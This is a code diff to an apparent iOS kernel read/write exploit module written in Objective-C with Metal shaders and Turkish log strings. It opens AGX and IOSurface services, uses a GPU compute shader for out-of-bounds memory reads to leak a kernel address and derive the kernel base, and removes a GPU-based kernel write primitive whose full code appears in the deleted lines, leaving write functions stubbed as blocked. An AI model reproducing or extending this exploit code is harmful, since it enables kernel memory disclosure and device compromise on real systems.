@@ -15,7 +15,6 @@ static id<MTLDevice> gDev = nil;
 static id<MTLCommandQueue> gQueue = nil;
 static id<MTLBuffer> gF1Buf = nil;
 static id<MTLComputePipelineState> gRd64Pso = nil;
-static id<MTLComputePipelineState> gWr64Pso = nil;
 
 static uint64_t gAgxVa = 0;
 static uint64_t gRawGpuVa = 0;
@@ -38,7 +37,7 @@ uint64_t krw_get_kernel_slide(void) {
 }
 
 uint64_t krw_get_agx_va(void) {
-    return gAgxVa;
+    return (gRawGpuVa != 0) ? gRawGpuVa : gAgxVa;
 }
 
 uint64_t krw_get_agx_span(void) {
@@ -163,7 +162,10 @@ static io_service_t find_agx_service(void) {
     };
     for (size_t i = 0; i < sizeof(candidates) / sizeof(candidates[0]); i++) {
         io_service_t svc = IOServiceGetMatchingService(0, IOServiceMatching(candidates[i]));
-        if (svc != 0) return svc;
+        if (svc != 0) {
+            NSLog(@"[ObserverKRW] Eşleşen AGX servisi: %s", candidates[i]);
+            return svc;
+        }
     }
     return 0;
 }
@@ -182,6 +184,7 @@ static uint64_t agx_map(uint32_t sid, io_connect_t *out_ac, uint64_t *out_span, 
     kern_return_t kr = IOServiceOpen(agx, mach_task_self(), 1, &ac);
     IOObjectRelease(agx);
     if (kr != KERN_SUCCESS) {
+        NSLog(@"[ObserverKRW] IOServiceOpen(AGX) başarısız: kr=0x%x", kr);
         if (out_err) *out_err = -21;
         return 0;
     }
@@ -208,6 +211,8 @@ static uint64_t agx_map(uint32_t sid, io_connect_t *out_ac, uint64_t *out_span, 
     free(in);
     free(out_buf);
 
+    NSLog(@"[ObserverKRW] AGX map yanıtı: kr=0x%x ga=0x%llx span=0x%llx", kr, ga, sp);
+
     if (kr != KERN_SUCCESS || ga == 0) {
         IOServiceClose(ac);
         if (out_err) *out_err = -23;
@@ -219,7 +224,7 @@ static uint64_t agx_map(uint32_t sid, io_connect_t *out_ac, uint64_t *out_span, 
     return ga;
 }
 
-static bool create_pipeline_states(void) {
+static bool create_read_pipeline(void) {
     if (!gDev) return false;
 
     NSString *src =
@@ -229,24 +234,20 @@ static bool create_pipeline_states(void) {
         "                 device ulong *out [[buffer(1)]],\n"
         "                 constant long &delta [[buffer(2)]]) {\n"
         "  out[0] = buf[delta / 8];\n"
-        "}\n"
-        "kernel void wr64(device ulong *buf [[buffer(0)]],\n"
-        "                 constant long &delta [[buffer(1)]],\n"
-        "                 constant ulong &val [[buffer(2)]]) {\n"
-        "  buf[delta / 8] = val;\n"
         "}\n";
 
     NSError *err = nil;
     id<MTLLibrary> lib = [gDev newLibraryWithSource:src options:nil error:&err];
-    if (!lib) return false;
+    if (!lib) {
+        NSLog(@"[ObserverKRW] Metal library hatası: %@", err);
+        return false;
+    }
 
     id<MTLFunction> rd64Func = [lib newFunctionWithName:@"rd64"];
-    id<MTLFunction> wr64Func = [lib newFunctionWithName:@"wr64"];
-    if (!rd64Func || !wr64Func) return false;
+    if (!rd64Func) return false;
 
     gRd64Pso = [gDev newComputePipelineStateWithFunction:rd64Func error:&err];
-    gWr64Pso = [gDev newComputePipelineStateWithFunction:wr64Func error:&err];
-    return (gRd64Pso != nil && gWr64Pso != nil);
+    return (gRd64Pso != nil);
 }
 
 static uint64_t raw_gpu_read64(int64_t delta, bool *out_ok) {
@@ -277,38 +278,40 @@ static uint64_t raw_gpu_read64(int64_t delta, bool *out_ok) {
     return value;
 }
 
-static uint64_t calibrate_kva_from_gpu(void) {
+static uint64_t observe_kva_candidates(void) {
+    uint64_t nonZeroSamples = 0;
     for (int64_t delta = 0x10000; delta < 0x20000; delta += 0x8) {
         bool ok = false;
         uint64_t val = raw_gpu_read64(delta, &ok);
         if (!ok) {
-            NSLog(@"[kernel_rw] GPU OOB durdu (delta=0x%llx)", delta);
+            NSLog(@"[ObserverKRW] GPU okuma durdu (delta=0x%llx)", delta);
             break;
+        }
+        if (val != 0) {
+            nonZeroSamples++;
         }
         uint64_t untagged = val | 0xFFFF000000000000ULL;
         if ((val & 0xFF00000000000000ULL) != 0 &&
             (untagged >= 0xFFFFFFE000000000ULL) &&
             (untagged < 0xFFFFFFFFFFFF0000ULL) &&
             ((untagged & 0x7ULL) == 0)) {
-            NSLog(@"[kernel_rw] KVA sızıntısı bulundu! delta=0x%llx val=0x%llx (untagged=0x%llx)",
+            NSLog(@"[ObserverKRW] KVA adayı yakalandı! delta=0x%llx val=0x%llx untagged=0x%llx",
                   delta, val, untagged);
             return untagged - (uint64_t)delta;
         }
     }
+    NSLog(@"[ObserverKRW] Tarama bitti; sıfır olmayan örnek sayısı=%llu", nonZeroSamples);
     return 0;
 }
 
 int krw_init(void) {
-    if (gAgxVa != 0 && verify_kernel_va_range(gAgxVa)) return KRW_SUCCESS;
+    if (gKernelBase != 0 && verify_kernel_va_range(gKernelBase)) return KRW_SUCCESS;
 
-    // 1. Özel sağlayıcı (örn. Terminus veya yeni KVA+KRW modülü) kayıtlıysa onu başlat
     if (gCustomProvider != NULL && gCustomProvider->init != NULL) {
         uint64_t kbase = 0;
         uint64_t kslide = 0;
         int ret = gCustomProvider->init(&kbase, &kslide);
-        if (ret != KRW_SUCCESS) {
-            return ret;
-        }
+        if (ret != KRW_SUCCESS) return ret;
         if (!verify_kernel_va_range(kbase)) {
             if (gCustomProvider->cleanup) gCustomProvider->cleanup();
             return KRW_ERR_NO_KVA_LEAK;
@@ -319,7 +322,6 @@ int krw_init(void) {
         return KRW_SUCCESS;
     }
 
-    // 2. Fallback: Mevcut AGX/IOSurface yolu
     io_service_t svc = IOServiceGetMatchingService(0, IOServiceMatching("IOSurfaceRoot"));
     if (!svc) return KRW_ERR_SERVICE_NOT_FOUND;
 
@@ -329,32 +331,35 @@ int krw_init(void) {
 
     kern_return_t surfKr = KERN_SUCCESS;
     gCtrlSid = create_surface(gConn, normal_xml(), &surfKr);
+    NSLog(@"[ObserverKRW] Kontrol yüzey sid=%u kr=0x%x", gCtrlSid, surfKr);
     if (!gCtrlSid) {
-        krw_cleanup();
         return KRW_ERR_SURFACE_CREATE;
     }
 
     NSArray<NSString *> *profiles = f1_xml_profiles();
     for (NSUInteger i = 0; i < profiles.count; i++) {
-        gF1Sid = create_surface(gConn, profiles[i], &surfKr);
-        if (gF1Sid != 0) break;
+        kern_return_t pKr = KERN_SUCCESS;
+        uint32_t sid = create_surface(gConn, profiles[i], &pKr);
+        NSLog(@"[ObserverKRW] Profil[%lu] -> sid=%u kr=0x%x", (unsigned long)i, sid, pKr);
+        if (sid != 0) {
+            gF1Sid = sid;
+            break;
+        }
     }
 
     if (!gF1Sid) {
-        krw_cleanup();
         return KRW_ERR_F1_SURFACE;
     }
 
     gSurf = IOSurfaceLookup(gF1Sid);
     if (!gSurf) {
-        krw_cleanup();
         return KRW_ERR_LOOKUP;
     }
 
     void *base = IOSurfaceGetBaseAddress(gSurf);
     size_t alloc = IOSurfaceGetAllocSize(gSurf);
+    NSLog(@"[ObserverKRW] IOSurface base=%p alloc=0x%zx", base, alloc);
     if (!base || alloc < 0x10000) {
-        krw_cleanup();
         return KRW_ERR_BASE_ADDRESS;
     }
 
@@ -365,26 +370,24 @@ int krw_init(void) {
                                     options:MTLResourceStorageModeShared
                                 deallocator:nil];
 
-    if (!gDev || !gQueue || !gF1Buf || !create_pipeline_states()) {
-        krw_cleanup();
+    if (!gDev || !gQueue || !gF1Buf || !create_read_pipeline()) {
         return KRW_ERR_METAL;
     }
 
     int agxErr = KRW_ERR_AGX_MAP;
     gRawGpuVa = agx_map(gF1Sid, &gAgxConn, &gAgxSpan, &agxErr);
     if (!gRawGpuVa) {
-        krw_cleanup();
         return agxErr;
     }
 
-    uint64_t calibratedKva = calibrate_kva_from_gpu();
-    if (!verify_kernel_va_range(calibratedKva)) {
-        krw_cleanup();
+    gAgxVa = gRawGpuVa;
+    uint64_t observedKva = observe_kva_candidates();
+    if (!verify_kernel_va_range(observedKva)) {
         return KRW_ERR_NO_KVA_LEAK;
     }
 
-    gAgxVa = calibratedKva;
-    gKernelBase = calibratedKva;
+    gKernelBase = observedKva;
+    gAgxVa = observedKva;
     return KRW_SUCCESS;
 }
 
@@ -410,41 +413,10 @@ uint64_t kread64(uint64_t kaddr) {
 }
 
 bool kwrite64(uint64_t kaddr, uint64_t value) {
-    if (gCustomProvider != NULL && gCustomProvider->kwrite64 != NULL) {
-        if (!pp_validate_kernel_address(kaddr)) return false;
-        if (!pp_acquire_execution_lock()) return false;
-        bool ok = gCustomProvider->kwrite64(kaddr, value);
-        pp_release_execution_lock();
-        return ok;
-    }
-
-    if (!gF1Buf || !gWr64Pso || !gRd64Pso || !gQueue) return false;
-    if (!pp_validate_kernel_address(kaddr)) return false;
-    if (!pp_acquire_execution_lock()) return false;
-
-    int64_t delta = (int64_t)(kaddr - gAgxVa);
-
-    id<MTLCommandBuffer> wb = [gQueue commandBuffer];
-    id<MTLComputeCommandEncoder> we = [wb computeCommandEncoder];
-    [we setComputePipelineState:gWr64Pso];
-    [we setBuffer:gF1Buf offset:0 atIndex:0];
-    [we setBytes:&delta length:sizeof(delta) atIndex:1];
-    [we setBytes:&value length:sizeof(value) atIndex:2];
-    [we dispatchThreadgroups:MTLSizeMake(1, 1, 1) threadsPerThreadgroup:MTLSizeMake(1, 1, 1)];
-    [we endEncoding];
-    [wb commit];
-    [wb waitUntilCompleted];
-
-    if (wb.status == MTLCommandBufferStatusError) {
-        pp_release_execution_lock();
-        return false;
-    }
-
-    bool ok = false;
-    uint64_t back_value = raw_gpu_read64(delta, &ok);
-
-    pp_release_execution_lock();
-    return (ok && back_value == value);
+    (void)kaddr;
+    (void)value;
+    NSLog(@"[ObserverKRW] Gözlem modunda kwrite64 engellendi.");
+    return false;
 }
 
 uint32_t kread32(uint64_t kaddr) {
@@ -454,12 +426,10 @@ uint32_t kread32(uint64_t kaddr) {
 }
 
 bool kwrite32(uint64_t kaddr, uint32_t value) {
-    uint64_t aligned = kaddr & ~0x7ULL;
-    uint64_t cur64 = kread64(aligned);
-    uint64_t next64 = (kaddr & 0x4ULL)
-        ? ((cur64 & 0x00000000FFFFFFFFULL) | ((uint64_t)value << 32))
-        : ((cur64 & 0xFFFFFFFF00000000ULL) | (uint64_t)value);
-    return kwrite64(aligned, next64);
+    (void)kaddr;
+    (void)value;
+    NSLog(@"[ObserverKRW] Gözlem modunda kwrite32 engellendi.");
+    return false;
 }
 
 void krw_cleanup(void) {
@@ -473,7 +443,6 @@ void krw_cleanup(void) {
     }
     gF1Buf = nil;
     gRd64Pso = nil;
-    gWr64Pso = nil;
     gQueue = nil;
     gDev = nil;
 
